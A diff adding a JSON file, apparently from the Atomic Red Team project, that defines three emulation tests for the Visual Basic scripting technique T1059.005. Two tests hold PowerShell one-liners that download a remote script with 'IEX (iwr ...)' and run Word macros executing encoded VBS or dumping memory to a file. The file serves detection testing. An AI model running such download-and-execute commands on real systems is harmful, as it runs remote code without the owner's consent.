@@ -1,0 +1,25 @@
+{
+  "ID": "T1059.005",
+  "Title": "Command and Scripting Interpreter: Visual Basic",
+  "Description": "Adversaries abuse Visual Basic (VBScript/VBA) to execute scripts and embedded macro code for reconnaissance, payload execution, and extracting data from memory on Windows systems.",
+  "atomic_tests": [
+    {
+      "title": "Visual Basic script execution to gather local computer information",
+      "auto_generated_guid": "1620de42-160a-4fe5-bbaf-d3fef0181ce9",
+      "description": "Runs a VBScript via cscript to collect local system information and writes the output to a text file in the temp directory.",
+      "command": "cscript \"#{vbscript}\" > $env:TEMP\\T1059.005.out.txt\n"
+    },
+    {
+      "title": "Encoded VBS code execution",
+      "auto_generated_guid": "e8209d5f-e42d-45e6-9c2f-633ac4f1eefa",
+      "description": "Downloads and executes a PowerShell helper script that loads a malicious Word macro via ScriptControl to run encoded VBS code.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroFile \"PathToAtomicsFolder\\T1059.005\\src\\T1059.005-macrocode.txt\" -officeProduct \"Word\" -sub \"Exec\"\n"
+    },
+    {
+      "title": "Extract Memory via VBA",
+      "auto_generated_guid": "8faff437-a114-4547-9a60-749652a03df6",
+      "description": "Uses a VBA macro to create a string in memory, obtain a pointer to it, and copy the memory contents to a binary file in the temp directory.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing) \nInvoke-Maldoc -macroFile \"PathToAtomicsFolder\\T1059.005\\src\\T1059_005-macrocode.txt\" -officeProduct \"Word\" -sub \"Extract\"\n"
+    }
+  ]
+}
